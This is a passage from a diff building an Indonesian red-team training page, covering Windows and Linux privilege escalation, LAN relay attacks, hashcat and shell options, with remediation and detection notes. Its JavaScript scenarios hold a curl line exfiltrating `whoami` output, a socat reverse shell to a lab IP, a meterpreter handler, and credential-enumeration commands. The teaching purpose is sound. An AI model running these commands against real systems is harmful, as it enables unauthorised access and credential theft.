+<span class="cm"># 2. Info patch OS &amp; hotfix (verifikasi KB sebelum berasumsi rentan CVE kernel Windows)</span>
+<span class="fn">systeminfo</span>
+<span class="fn">Get-HotFix</span> | <span class="fn">Sort-Object</span> InstalledOn -Descending | <span class="fn">Select-Object</span> -First 10
+
+<span class="cm"># 3. Cari Unquoted Service Path di luar C:\Windows\ (wmic deprecated di Win11/2025 -> pakai CIM!)</span>
+<span class="fn">Get-CimInstance</span> Win32_Service | <span class="fn">Where-Object</span> {
+  $_.PathName -and $_.PathName -notmatch <span class="st">'^"'</span> -and $_.PathName -notmatch <span class="st">'C:\\Windows'</span> -and $_.PathName -match <span class="st">' '</span>
+} | <span class="fn">Select-Object</span> Name, StartMode, PathName
+
+<span class="cm"># 4. Periksa ACL biner service, Scheduled Tasks non-Microsoft, &amp; AlwaysInstallElevated</span>
+<span class="fn">icacls</span> <span class="st">"C:\Program Files\CorpApp\svc.exe"</span>
+<span class="fn">reg query</span> <span class="st">"HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer"</span> /v AlwaysInstallElevated
+<span class="fn">reg query</span> <span class="st">"HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer"</span> /v AlwaysInstallElevated
+
+<span class="cm"># 5. Periksa Credential Manager, sisa Unattend.xml, dan riwayat PowerShell user aktif</span>
+<span class="fn">cmdkey</span> /list
+<span class="fn">Get-Content</span> (Get-PSReadlineOption).HistorySavePath -ErrorAction SilentlyContinue</pre></div>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Lab — Windows PrivEsc Deep-Dive Explorer &amp; Hardening Tracker (8 Vektor)</div>
+    <div class="viz-body">
+      <p style="font-size:13px;color:var(--text2);margin-bottom:10px;">Klik setiap temuan eskalasi hak Windows untuk mempelajari mekanisme, perintah audit (modern CIM/PowerShell), remediasi administrator, dan jejak deteksi Event ID / Sysmon.</p>
+      <div class="cs-ctrl-row" id="rt4_win_filters">
+        <button class="cs-pill-btn active" data-risk="all">Semua (8)</button>
+        <button class="cs-pill-btn" data-risk="Kritis">Kritis</button>
+        <button class="cs-pill-btn" data-risk="Tinggi">Tinggi</button>
+        <button class="cs-pill-btn" data-risk="Sedang">Sedang</button>
+        <span style="margin-left:auto;font-family:'IBM Plex Mono',monospace;font-size:11px;color:var(--text3);" id="rt4_win_score">Paparan: 100% (8/8 aktif)</span>
+      </div>
+      <div class="cs-meter-track" style="margin-bottom:14px;">
+        <div class="cs-meter-fill" id="rt4_win_meter" style="width:100%;background:var(--coral);"></div>
+      </div>
+      <div class="cs-split-2">
+        <div class="rt4-card-list" id="rt4_win_list"></div>
+        <div class="rt4-detail-box" id="rt4_win_detail"></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>Perbandingan Tool Enumerasi Windows: winPEAS vs Seatbelt vs Audit Manual</h4>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Tool</th>
+          <th>Kekuatan Utama</th>
+          <th>Catatan OpSec / Kestabilan</th>
+          <th>Alternatif Defensif</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>Manual CIM/PS</td>
+          <td>Cepat, nol binary baru, berjalan di Windows Server 2019–2025 tanpa <code>wmic</code>.</td>
+          <td>Paling stabil; gunakan read-only query saja.</td>
+          <td>Baseline CIS + PowerShell Constrained Mode.</td>
+        </tr>
+        <tr>
+          <td>winPEAS</td>
+          <td>Peta visual menyeluruh (privs, services, registry, DLL hijack, kredensial).</td>
+          <td>Sangat berisik di Defender/EDR — sering ditandai sebagai signature publik!</td>
+          <td>Gunakan untuk audit berkala host lab / gold image.</td>
+        </tr>
+        <tr>
+          <td>Seatbelt</td>
+          <td>Output bersih per kategori (<em>-group=system</em>, <em>-group=user</em>, DPAPI, vault).</td>
+          <td>Lebih terstruktur untuk pelaporan; tetap picu AMSI/EDR jika tanpa koordinasi.</td>
+          <td>Audit konfigurasi via GPO / Intune / Qualys.</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="cmp">
+    <div class="cmpc bad">
+      <div class="cmph">✕ Urutan Pencarian Unquoted Path &amp; DLL Rentan</div>
+      <div class="cmpb"><pre>ImagePath: C:\Program Files\Corp App\svc.exe
+Windows mencoba berurutan:
+  1. C:\Program.exe
+  2. C:\Program Files\Corp.exe
+  3. C:\Program Files\Corp App\svc.exe
+
+DLL Search: folder aplikasi → System32 → PATH
+(folder user-writable di PATH = DLL hijack!)</pre></div>
+    </div>
+    <div class="cmpc good">
+      <div class="cmph">✓ Hardening Service, Registry &amp; SafeDllSearchMode</div>
+      <div class="cmpb"><pre>ImagePath: "C:\Program Files\Corp App\svc.exe"
+ACL biner &amp; folder: SYSTEM + Admins Full only
+AlwaysInstallElevated: 0 di HKLM dan HKCU
+SafeDllSearchMode = 1 + set default PATH ketat
+Akun layanan: gMSA / Virtual Account (tanpa pass)</pre></div>
+    </div>
+  </div>
+
+  <div class="callout tip">
+    <span class="cico">🛡️</span>
+    <div class="ctxt">
+      <strong>DPAPI, Credential Manager &amp; Transisi ke Fase 5 (Active Directory)</strong>
+      Pada Windows, <strong>DPAPI</strong> (<em>Data Protection API</em>) mengenkripsi secret di Chrome/Edge, Credential Manager, dan Wi-Fi menggunakan kunci yang diturunkan dari kredensial user (atau kunci domain pada <code>AD DS Backup Key</code>). Begitu satu workstation berhasil dieksploitasi hingga <code>SYSTEM</code>, seluruh kredensial lokal dapat menjadi batu loncatan menuju domain — itulah sebabnya kita melanjutkan ke <strong>Fase 5: Active Directory, Kerberos &amp; C2</strong>!
+    </div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan Modul 4.5</h3>
+    <p>Eskalasi hak Windows modern sangat bergantung pada penguasaan token privileges (<code>SeImpersonate</code>, <code>SeBackup</code>), ACL layanan/Registry, <code>AlwaysInstallElevated</code>, DPAPI, serta DLL search order hijacking. Ganti pemanggilan <code>wmic</code> lama dengan <code>Get-CimInstance</code>, kunci ImagePath dengan tanda kutip ganda, dan batasi hak tulis non-admin di seluruh <code>Program Files</code> dan entri <code>PATH</code>.</p>
+    <ul>
+      <li><strong>Latihan 1:</strong> Di explorer Windows, jelaskan mengapa <em>Unquoted Service Path</em> tidak otomatis dapat dieksploitasi bila seluruh folder induk sudah terkunci ACL-nya hanya untuk Admin/SYSTEM.</li>
+      <li><strong>Latihan 2:</strong> Bandingkan hak <code>SeImpersonatePrivilege</code> (biasanya milik akun IIS/SQL) dengan <code>SeBackupPrivilege</code> (mampu membaca file terkunci seperti SAM/SYSTEM).</li>
+      <li><strong>Latihan 3:</strong> Tulis satu skrip PowerShell audit <em>read-only</em> yang memeriksa status <code>AlwaysInstallElevated</code> dan unquoted service path pada VM lab Windows.</li>
+    </ul>
+  </div>
+
+  <div class="topic-nav" style="margin-top:28px;">
+    <div class="topic-nav-info">
+      <div class="topic-nav-counter">Akhir Fase 04 · Indeks 19/29</div>
+      <div class="topic-nav-title">Lanjut ke Fase 5 — Active Directory, Kerberos, ADCS &amp; C2</div>
+    </div>
+    <div class="topic-nav-btns">
+      <button class="tnbtn" onclick="goTo(18)">← 4.4 Linux PrivEsc</button>
+      <button class="tnbtn primary" onclick="goToPage('rtfi5')">Fase 5 →</button>
+    </div>
+  </div>
+</div><!-- /rt4e -->
+</section>
+
+<script>
+(function(){
+  /* ---------------------------------------------------------------------
+     4.1 — Internal LAN Attack & GPO/Switch Hardening Simulator
+     --------------------------------------------------------------------- */
+  var lanState = { dai:false, llmnr:false, smb:false, ldap:false };
+  var lanScenarios = [
+    {
+      id:'l1', src:'10.10.20.88 → 10.10.20.42', proto:'ARP',
+      vec:'ARP Spoofing (Gateway 10.10.20.1)', blockedBy:'dai',
+      whyBlocked:'Diblokir DAI: Switch memvalidasi paket ARP terhadap tabel binding DHCP Snooping dan menjatuhkan paket ARP palsu dari port workstation.',
+      whyOpen:'BERHASIL (MitM): Tanpa Dynamic ARP Inspection, seluruh trafik 10.10.20.42 menuju gateway dibelokkan melalui 10.10.20.88.',
+      ev:'Switch Log: %DAI-4-DHCP_SNOOPING_DENY / Zeek weird.log (arp_cache_poisoning).'
+    },
+    {
+      id:'l2', src:'10.10.20.42 → 224.0.0.252', proto:'LLMNR/NBT-NS',
+      vec:'Responder Capture (NetNTLMv2)', blockedBy:'llmnr',
+      whyBlocked:'Diblokir GPO: Multicast Name Resolution (LLMNR) dan NetBIOS over TCP/IP (Option 0x2) dinonaktifkan sehingga typo hostname berhenti di DNS.',
+      whyOpen:'BERHASIL (Hash Capture): Workstation gagal di DNS lalu broadcast LLMNR/NBT-NS; Responder menjawab palsu & memanen hash NetNTLMv2.',
+      ev:'Jaringan: host non-server menjawab banyak query UDP 5355/137 berbeda.'
+    },
+    {
+      id:'l3', src:'10.10.20.88 → 10.10.20.42', proto:'DHCPv6/RA',
+      vec:'mitm6 IPv6 DNS Takeover + WPAD', blockedBy:'dai',
+      whyBlocked:'Diblokir L2: RA Guard & DHCPv6 Guard di switch hanya mengizinkan paket router/DHCPv6 dari uplink resmi.',
+      whyOpen:'BERHASIL (DNS Hijack): Klien memprioritaskan IPv6; rogue DHCPv6 mengubah DNS IPv6 dan memicu permintaan WPAD palsu.',
+      ev:'ICMPv6 Router Advertisement liar dari port akses karyawan (Suricata/Zeek).'
+    },
+    {
+      id:'l4', src:'10.10.20.88 → 10.10.30.18', proto:'SMB2 :445',
+      vec:'NTLM Relay ke app-srv02 (SMB)', blockedBy:'smb',
+      whyBlocked:'Diblokir GPO: SMB Signing wajib (Always Required). Penyerang tidak punya session key korban untuk menandatangani perintah SMB.',
+      whyOpen:'BERHASIL (Relay RCE): Karena app-srv02 menyetel SMB Signing = Not Required, autentikasi admin yang tertangkap dapat langsung direlay!',
+      ev:'Event 4624 Type 3 anomali + trafik port 445 antar-workstation/non-standar.'
+    },
+    {
+      id:'l5', src:'10.10.20.88 → 10.10.40.10', proto:'LDAP :389',
+      vec:'NTLM Relay ke DC01 (RBCD Write)', blockedBy:'ldap',
+      whyBlocked:'Diblokir DC: LDAPServerIntegrity = 2 (Require Signing) menolak sesi LDAP tanpa integritas kriptografis yang valid.',
+      whyOpen:'BERHASIL (LDAP Relay): Autentikasi komputer berhasil direlay ke LDAP port 389 yang belum mewajibkan signing — berisiko modifikasi ACL/RBCD!',
+      ev:'DC Directory Service Event 2886 / 2889 (unsigned/clear LDAP binds).'
+    },
+    {
+      id:'l6', src:'10.10.20.88 → 10.10.40.10', proto:'LDAPS :636',
+      vec:'NTLM Relay TLS ke DC01 (Bypass TLS)', blockedBy:'ldap',
+      whyBlocked:'Diblokir EPA: LdapEnforceChannelBinding = 2 (Always) memverifikasi token ikatan kanal TLS ujung-ke-ujung dan memutus relay.',
+      whyOpen:'BERHASIL (LDAPS Relay): Meski memakai TLS, tanpa Channel Binding (EPA) penyerang dapat menjembatani dua koneksi TLS terpisah ke DC01.',
+      ev:'DC Event 3039 (LDAP bind tanpa Channel Binding Token) + audit akun baru 4741.'
+    }
+  ];
+
+  var lanTbody = document.getElementById('rt4_lan_tbody');
+  var lanDetail = document.getElementById('rt4_lan_detail');
+  var lanBadge = document.getElementById('rt4_lan_badge');
+  var lanMeter = document.getElementById('rt4_lan_meter');
+  var lanWrap = document.getElementById('rt4_lan_toggles');
+
+  function renderLan(){
+    if (!lanTbody) return;
+    while (lanTbody.firstChild) lanTbody.removeChild(lanTbody.firstChild);
+    var openCount = 0;
+    lanScenarios.forEach(function(sc, idx){
+      var blocked = Boolean(lanState[sc.blockedBy]);
+      if (!blocked) openCount++;
+      var tr = document.createElement('tr');
+      tr.style.cursor = 'pointer';
+      [String(idx+1), sc.src, sc.proto, sc.vec].forEach(function(val){
+        var td = document.createElement('td');
+        td.textContent = val;
+        tr.appendChild(td);
+      });
+      var tdRes = document.createElement('td');
+      var sp = document.createElement('span');
+      sp.className = blocked ? 'cs-badge-green' : 'cs-badge-red';
+      sp.textContent = blocked ? 'DIBLOKIR' : 'TEMBUS';
+      tdRes.appendChild(sp);
+      tr.appendChild(tdRes);
+      tr.addEventListener('click', function(){
+        if (lanDetail) {
+          lanDetail.textContent =
+            'Skenario #' + (idx+1) + ' — ' + sc.vec + ' [' + sc.proto + ']\n' +
+            'Status   : ' + (blocked ? sc.whyBlocked : sc.whyOpen) + '\n' +
+            'Deteksi  : ' + sc.ev;
+        }
+      });
+      lanTbody.appendChild(tr);
+    });
+    var pct = Math.round((openCount / lanScenarios.length) * 100);
+    if (lanMeter) {
+      lanMeter.style.width = pct + '%';
+      lanMeter.style.background = openCount === 0 ? 'var(--green)' : (openCount <= 2 ? 'var(--amber)' : 'var(--coral)');
+    }
+    if (lanBadge) {
+      lanBadge.className = openCount === 0 ? 'cs-badge-green' : (openCount <= 2 ? 'cs-badge-amber' : 'cs-badge-red');
+      lanBadge.textContent = openCount === 0 ? 'TERKENDALI · 0/6 TEMBUS' : (openCount + '/6 SERANGAN BERHASIL');
+    }
+  }
+  if (lanWrap) {
+    lanWrap.querySelectorAll('.cs-pill-btn').forEach(function(btn){
+      btn.addEventListener('click', function(){
+        var k = btn.getAttribute('data-def');
+        lanState[k] = !lanState[k];
+        btn.classList.toggle('active', lanState[k]);
+        btn.setAttribute('aria-pressed', lanState[k] ? 'true' : 'false');
+        var lbl = btn.textContent.replace(/^[○●]\s*/, '');
+        btn.textContent = (lanState[k] ? '● ' : '○ ') + lbl;
+        renderLan();
+      });
+    });
+  }
+  renderLan();
+
+  /* ---------------------------------------------------------------------
+     4.2 — Hashcat Entropy & Illustrative Crack-Time Calculator
+     --------------------------------------------------------------------- */
+  var hcAlgos = {
+    ntlm:        { mode:'1000',   rate:1.6e11, label:'NTLM (unsalted MD4)',           note:'Sangat cepat di GPU modern; wajib passphrase panjang + MFA!' },
+    netntlmv2:   { mode:'5600',   rate:3.2e9,  label:'NetNTLMv2 (LAN capture)',       note:'Matikan LLMNR/NBT-NS agar hash tidak pernah tertangkap.' },
+    tgs_rc4:     { mode:'13100',  rate:2.4e9,  label:'Kerberoast TGS RC4 (0x17)',     note:'Segera migrasi service account ke gMSA + AES-256.' },
+    tgs_aes:     { mode:'19700',  rate:8.0e5,  label:'Kerberoast TGS AES-256 (0x12)', note:'~3000× lebih lambat dari RC4, namun password pendek tetap rawan.' },
+    sha512crypt: { mode:'1800',   rate:4.5e5,  label:'SHA-512crypt (/etc/shadow)',    note:'Gunakan yescrypt/Argon2id serta nonaktifkan login password SSH.' },
+    bcrypt12:    { mode:'3200',   rate:1.8e4,  label:'bcrypt (cost=12)',              note:'Kuat terhadap brute-force GPU, namun tetap rentan kamus umum.' },
+    argon2id:    { mode:'34000*', rate:2.8e2,  label:'Argon2id (m=64MB, t=3, p=1)',   note:'Memory-hard: memaksa biaya RAM tinggi di setiap tebakan GPU/ASIC.' }
+  };
+
+  function fmtNum(n){
+    if (n < 1e3) return Math.round(n).toLocaleString('id-ID');
+    var exp = Math.floor(Math.log10(n));
+    var mant = (n / Math.pow(10, exp)).toFixed(2);
+    return mant + ' × 10^' + exp;
+  }
+  function fmtRate(r){
+    if (r >= 1e9) return (r / 1e9).toFixed(2) + ' GH/s';
+    if (r >= 1e6) return (r / 1e6).toFixed(2) + ' MH/s';
+    if (r >= 1e3) return (r / 1e3).toFixed(2) + ' kH/s';
+    return Math.round(r) + ' H/s';
+  }
+  function fmtTime(sec){
+    if (sec < 1) return '< 1 detik';
+    if (sec < 60) return sec.toFixed(1) + ' detik';
+    if (sec < 3600) return (sec / 60).toFixed(1) + ' menit';
+    if (sec < 86400) return (sec / 3600).toFixed(1) + ' jam';
+    if (sec < 86400 * 365) return (sec / 86400).toFixed(1) + ' hari';
+    var yrs = sec / (86400 * 365);
+    if (yrs < 1e3) return yrs.toFixed(1) + ' tahun';
+    if (yrs < 1e6) return (yrs / 1e3).toFixed(1) + ' ribu tahun';
+    if (yrs < 1e9) return (yrs / 1e6).toFixed(1) + ' juta tahun';
+    return fmtNum(yrs) + ' tahun';
+  }
+
+  var hcAlgoEl = document.getElementById('rt4_hc_algo');
+  var hcRigEl  = document.getElementById('rt4_hc_rig');
+  var hcCsEl   = document.getElementById('rt4_hc_charset');
+  var hcLenEl  = document.getElementById('rt4_hc_len');
+
+  function updateHC(){
+    if (!hcAlgoEl || !hcRigEl || !hcCsEl || !hcLenEl) return;
+    var algo = hcAlgos[hcAlgoEl.value];
+    var mult = parseFloat(hcRigEl.value) || 1;
+    var L = parseInt(hcLenEl.value, 10) || 10;
+    var cs = hcCsEl.value;
+    var lbl = document.getElementById('rt4_hc_len_lbl');
+    if (lbl) lbl.textContent = String(L);
+
+    var keyspace = 1;
+    var maskStr = '';
+    if (cs === 'policy') {
+      var lowCount = Math.max(1, L - 4);
+      keyspace = 26 * Math.pow(26, lowCount) * 10 * 10 * 33;
+      maskStr = '?u' + new Array(lowCount + 1).join('?l') + '?d?d?s';
+    } else {
+      var N = parseInt(cs, 10) || 95;
+      keyspace = Math.pow(N, L);
+      var tok = N === 10 ? '?d' : (N === 26 ? '?l' : '?a');
+      maskStr = new Array(Math.min(L, 12) + 1).join(tok) + (L > 12 ? '...' : '');
+    }
+    var entropy = Math.log(keyspace) / Math.LN2;
+    var effRate = algo.rate * mult;
+    var avgSec = (keyspace / 2) / effRate;
+
+    var elEnt = document.getElementById('rt4_hc_entropy');
+    var elKs  = document.getElementById('rt4_hc_keyspace');
+    var elRt  = document.getElementById('rt4_hc_rate');
+    var elTm  = document.getElementById('rt4_hc_time');
+    var elVd  = document.getElementById('rt4_hc_verdict');
+    var elCmd = document.getElementById('rt4_hc_cmd');
+
+    if (elEnt) elEnt.textContent = entropy.toFixed(1) + ' bit';
+    if (elKs) elKs.textContent = 'Keyspace: ' + fmtNum(keyspace);
+    if (elRt) elRt.textContent = fmtRate(effRate);
+    if (elTm) {
+      elTm.textContent = fmtTime(avgSec);
+      elTm.style.color = avgSec < 86400 ? '#fca5a5' : (avgSec < 86400 * 365 * 10 ? '#fde68a' : '#86efac');
+    }
+    if (elVd) elVd.textContent = avgSec < 3600 ? 'KRITIS — jebol seketika' : (avgSec < 86400 * 365 ? 'Lemah — rawan offline' : (avgSec < 86400 * 365 * 100 ? 'Sedang — tingkatkan L / MFA' : 'Kuat vs brute-force murni'));
+    if (elCmd) {
+      elCmd.textContent =
+        '# Contoh perintah audit lab (mode ' + algo.label + ')\n' +
+        'hashcat -m ' + algo.mode.replace('*','') + ' -a 3 lab_hashes.txt \'' + maskStr + '\' -O\n' +
+        '# Rekomendasi: ' + algo.note;
+    }
+  }
+  [hcAlgoEl, hcRigEl, hcCsEl, hcLenEl].forEach(function(el){
+    if (el) el.addEventListener('input', updateHC);
+    if (el) el.addEventListener('change', updateHC);
+  });
+  updateHC();
+
+  /* ---------------------------------------------------------------------
+     4.3 — Safe Shell & Payload Decision Explorer
+     --------------------------------------------------------------------- */
+  var shellScenarios = {
+    poc: {
+      title:'Verifikasi RCE Produksi (Non-Destruktif)',
+      badge:'PALING AMAN (RoE)', bcls:'cs-badge-green',
+      when:'Anda menemukan potensi Command Injection / SSTI / Deserialization pada server produksi aktif.',
+      choice:'JANGAN membuka reverse shell interaktif! Cukup jalankan perintah baca tunggal (id / whoami) atau DNS callback unik ke Interactsh milik lab.',
+      cmd:'curl -s http://10.10.20.99/ping?id=$(whoami | base64 -w0)   # atau DNS OAST unik\n# Catat output timestamp UTC, screenshot tersensor, lalu lanjut buat laporan.',
+      det:'Proxy/DNS log melihat egress tak lazim dari user aplikasi (www-data/node) menuju domain OAST baru.'
+    },
+    rev_tls: {
+      title:'Reverse Shell Terenkripsi TLS (Lab Egress Terbatas)',
+      badge:'DIREKOMENDASIKAN', bcls:'cs-badge-blue',
+      when:'Engagement Red Team / lab mewajibkan sesi interaktif dan firewall memblokir seluruh port masuk (inbound) namun mengizinkan port keluar 443.',
+      choice:'Gunakan kanal terenkripsi TLS (socat OPENSSL / mTLS C2 resmi) agar perintah dan data pengujian klien tidak terbaca polos oleh penyadap LAN.',
+      cmd:'socat -d -d OPENSSL-LISTEN:443,cert=lab.pem,verify=0,reuseaddr STDOUT\n# Di target lab: socat OPENSSL:10.10.20.99:443,verify=0 EXEC:/bin/bash,pty,stderr,setsid',
+      det:'Zeek/Firewall melihat sesi TLS berdurasi panjang dengan sertifikat self-signed (JA3/JA4 anomali) ke IP non-CDN.'
+    },
+    staged: {
+      title:'Payload Staged (Buffer / Ruang Injeksi Sempit)',
+      badge:'RAWAN PUTUS', bcls:'cs-badge-amber',
+      when:'Eksploitasi memori atau payload web hanya menyediakan beberapa ratus byte sehingga tidak muat menampung shell/agent utuh.',
+      choice:'Gunakan stager kecil (nama payload memakai garis miring "/"), namun pastikan listener cocok (multi/handler — bukan nc biasa!).',
+      cmd:'msfconsole -q -x "use exploit/multi/handler; set payload linux/x64/meterpreter/reverse_tcp; set LHOST 10.10.20.99; set LPORT 4443; options"',
+      det:'IDS/NDR mendeteksi lonjakan transfer byte tahap kedua (stage) tepat setelah koneksi TCP pendek.'
+    },
+    bind: {
+      title:'Bind Shell (Hanya Segmen Lab Terisolasi)',
+      badge:'HINDARI DI PRODUKSI', bcls:'cs-badge-red',
+      when:'Target lab berada di segmen terisolasi tanpa rute keluar (no egress) dan kebijakan mengizinkan koneksi masuk dari jump host.',
+      choice:'Bind shell membuka port listening di target — sangat berisiko diakses pihak lain tanpa autentikasi dan mudah tertangkap firewall/netstat.',
+      cmd:'# Hindari unauthenticated bind shell di produksi! Gunakan SSH authorized_keys sementara berizin RoE atau tunnel ber-mTLS.\nss -tulpn | grep 5555   # cara defender langsung menemukan port listening liar',
+      det:'EDR/Sysmon ID 3 & socket listener baru dari proses non-daemon (bash/python/nc).'
+    }
+  };
+
+  var shTabs = document.getElementById('rt4_sh_tabs');
+  var shBox = document.getElementById('rt4_sh_box');
+  function renderShell(key){
+    if (!shBox) return;
+    var s = shellScenarios[key] || shellScenarios.poc;
+    while (shBox.firstChild) shBox.removeChild(shBox.firstChild);
+
+    var hdr = document.createElement('div');
+    hdr.style.cssText = 'display:flex;justify-content:space-between;align-items:center;gap:8px;flex-wrap:wrap;margin-bottom:8px;';
+    var t = document.createElement('strong');
+    t.style.cssText = 'font-size:14px;color:var(--text);';
+    t.textContent = s.title;
+    var b = document.createElement('span');
+    b.className = s.bcls;
+    b.textContent = s.badge;
+    hdr.appendChild(t); hdr.appendChild(b); shBox.appendChild(hdr);
+
+    function addSec(label, body, isCode){
+      var l = document.createElement('div'); l.className = 'rt4-meta-lbl'; l.textContent = label; shBox.appendChild(l);
+      if (isCode) {
+        var c = document.createElement('div'); c.className = 'cs-console'; c.style.cssText = 'padding:10px 12px;font-size:11px;'; c.textContent = body; shBox.appendChild(c);
+      } else {
+        var p = document.createElement('p'); p.style.cssText = 'font-size:12.5px;color:var(--text2);line-height:1.6;margin:0;'; p.textContent = body; shBox.appendChild(p);
+      }
+    }
+    addSec('Kapan Skenario Ini Muncul', s.when, false);
+    addSec('Rekomendasi Praktisi', s.choice, false);
+    addSec('Pola Lab / Verifikasi', s.cmd, true);
+    addSec('Indikator Deteksi Blue Team', s.det, false);
+  }
+  if (shTabs) {
+    var sBtns = shTabs.querySelectorAll('.cs-pill-btn');
+    sBtns.forEach(function(btn){
+      btn.addEventListener('click', function(){
+        sBtns.forEach(function(x){ x.classList.remove('active'); });
+        btn.classList.add('active');
+        renderShell(btn.getAttribute('data-sc'));
+      });
+    });
+  }
+  renderShell('poc');
+
+  /* ---------------------------------------------------------------------
+     4.4 & 4.5 — Reusable Safe PrivEsc Deep-Dive Explorer Factory
+     --------------------------------------------------------------------- */
+  function createPrivEscExplorer(cfg){
+    var curRisk = 'all';
+    var curId = cfg.items[0].id;
+    var fixed = {};
+    var filterWrap = document.getElementById(cfg.filterId);
+    var listEl = document.getElementById(cfg.listId);
+    var detEl = document.getElementById(cfg.detailId);
+    var meterEl = document.getElementById(cfg.meterId);
+    var scoreEl = document.getElementById(cfg.scoreId);
+
+    function clsFor(r){
+      return r === 'Kritis' ? 'cs-badge-red' : (r === 'Tinggi' ? 'cs-badge-amber' : 'cs-badge-blue');
+    }
+    function updateMeter(){
+      var done = cfg.items.filter(function(it){ return Boolean(fixed[it.id]); }).length;
+      var active = cfg.items.length - done;
+      var pct = Math.round((active / cfg.items.length) * 100);
+      if (scoreEl) scoreEl.textContent = 'Paparan: ' + pct + '% (' + active + '/' + cfg.items.length + ' aktif)';
+      if (meterEl) {
+        meterEl.style.width = pct + '%';
+        meterEl.style.background = pct >= 60 ? 'var(--coral)' : (pct >= 25 ? 'var(--amber)' : 'var(--green)');
+      }
+    }
+    function renderDetail(it){
+      if (!detEl) return;
+      while (detEl.firstChild) detEl.removeChild(detEl.firstChild);
+      var hdr = document.createElement('div');
+      hdr.style.cssText = 'display:flex;justify-content:space-between;align-items:center;gap:8px;flex-wrap:wrap;margin-bottom:8px;';
+      var st = document.createElement('strong'); st.style.cssText = 'font-size:14px;color:var(--text);'; st.textContent = it.title;
+      var bg = document.createElement('span');
+      bg.className = fixed[it.id] ? 'cs-badge-green' : clsFor(it.risk);
+      bg.textContent = fixed[it.id] ? 'TERKOREKSI' : 'Risiko: ' + it.risk;
+      hdr.appendChild(st); hdr.appendChild(bg); detEl.appendChild(hdr);
+
+      function add(lbl, val, code){
+        var l = document.createElement('div'); l.className = 'rt4-meta-lbl'; l.textContent = lbl; detEl.appendChild(l);
+        if (code) {
+          var pre = document.createElement('div'); pre.className = 'cs-console'; pre.style.cssText = 'padding:9px 11px;font-size:11px;'; pre.textContent = val; detEl.appendChild(pre);
+        } else {
+          var p = document.createElement('p'); p.style.cssText = 'font-size:12.5px;color:var(--text2);line-height:1.6;margin:0;'; p.textContent = val; detEl.appendChild(p);
+        }
+      }
+      add('Perintah Audit / Deteksi', it.cmd, true);
+      add('Mekanisme Eskalasi', it.mech, false);
+      add('Remediasi Konkret', it.fix, false);
+      add('Sinyal Deteksi Berkelanjutan', it.det, false);
+    }
+    function renderList(){
+      if (!listEl) return;
+      while (listEl.firstChild) listEl.removeChild(listEl.firstChild);
+      var vis = cfg.items.filter(function(it){ return curRisk === 'all' || it.risk === curRisk; });
+      if (!vis.length) return;
+      if (!vis.some(function(x){ return x.id === curId; })) curId = vis[0].id;
+      vis.forEach(function(it){
+        var isSel = it.id === curId;
+        var isFix = Boolean(fixed[it.id]);
+        var row = document.createElement('div');
+        row.className = 'rt4-item-row' + (isSel ? ' selected' : '');
+        var chk = document.createElement('input');
+        chk.type = 'checkbox'; chk.checked = isFix;
+        chk.setAttribute('aria-label', 'Tandai ' + it.title + ' terkoreksi');
+        chk.style.cssText = 'accent-color:#4ade80;cursor:pointer;flex-shrink:0;';
+        chk.addEventListener('click', function(ev){
+          ev.stopPropagation();
+          fixed[it.id] = chk.checked;
+          renderList();
+        });
+        var nm = document.createElement('div');
+        nm.style.cssText = 'flex:1;min-width:0;font-size:12.5px;font-weight:500;color:' + (isFix ? 'var(--text3)' : 'var(--text)') + ';' + (isFix ? 'text-decoration:line-through;' : '');
+        nm.textContent = it.title;
+        var bdg = document.createElement('span');
+        bdg.className = isFix ? 'cs-badge-green' : clsFor(it.risk);
+        bdg.textContent = isFix ? 'Fixed' : it.risk;
+        row.appendChild(chk); row.appendChild(nm); row.appendChild(bdg);
+        row.addEventListener('click', function(){ curId = it.id; renderList(); });
+        listEl.appendChild(row);
+        if (isSel) renderDetail(it);
+      });
+      updateMeter();
+    }
+    if (filterWrap) {
+      var btns = filterWrap.querySelectorAll('.cs-pill-btn');
+      btns.forEach(function(btn){
+        btn.addEventListener('click', function(){
+          btns.forEach(function(x){ x.classList.remove('active'); });
+          btn.classList.add('active');
+          curRisk = btn.getAttribute('data-risk') || 'all';
+          renderList();
+        });
+      });
+    }
+    renderList();
+  }
+
+  createPrivEscExplorer({
+    filterId:'rt4_lx_filters', listId:'rt4_lx_list', detailId:'rt4_lx_detail',
+    meterId:'rt4_lx_meter', scoreId:'rt4_lx_score',
+    items:[
+      {
+        id:'lx1', title:'SUID / SGID Custom & Relative PATH Hijack', risk:'Tinggi',
+        cmd:'find / -perm -4000 -type f 2>/dev/null',
+        mech:'Binary milik root dengan bit SUID berjalan sebagai EUID=0. Jika biner memanggil perintah tanpa path absolut (mis. "service" alih-alih "/usr/sbin/service") atau tercantum di GTFOBins, user dapat menyuntikkan direktori buatan di awal $PATH.',
+        fix:'Cabut bit SUID yang tidak esensial (chmod u-s), gunakan path absolut dan sanitize env pada program C wrapper, serta mount /tmp dan /home dengan opsi nosuid,nodev.',
+        det:'auditd: rule execve euid=0 dari auid non-root serta pantau perubahan chmod 4xxx.'
+      },
+      {
+        id:'lx2', title:'sudo -l (NOPASSWD, Wildcard & LD_PRELOAD)', risk:'Kritis',
+        cmd:'sudo -l',
+        mech:'Izin NOPASSWD ke interpreter/editor (python3, vim, find), wildcard pada tar/rsync (--checkpoint-action), atau opsi env_keep+=LD_PRELOAD memungkinkan escape langsung menjadi root shell.',
+        fix:'Larang wildcard dan binary interaktif di /etc/sudoers, jangan simpan LD_PRELOAD pada env_keep, dan gunakan wrapper teraudit tanpa argumen liar.',
+        det:'Monitoring journald / auth.log untuk pola sudo ke binary GTFOBins.'
+      },
+      {
+        id:'lx3', title:'Linux Capabilities (cap_setuid / cap_dac_read_search)', risk:'Tinggi',
+        cmd:'getcap -r / 2>/dev/null',
+        mech:'cap_setuid+ep pada python3/perl memungkinkan proses menaikkan UID ke 0 tanpa SUID. cap_dac_read_search memungkinkan pembacaan file sensitif (/etc/shadow, SSH key root).',
+        fix:'Bersihkan capability berlebih dengan setcap -r; berikan hanya cap_net_bind_service jika layanan non-root memang butuh port <1024.',
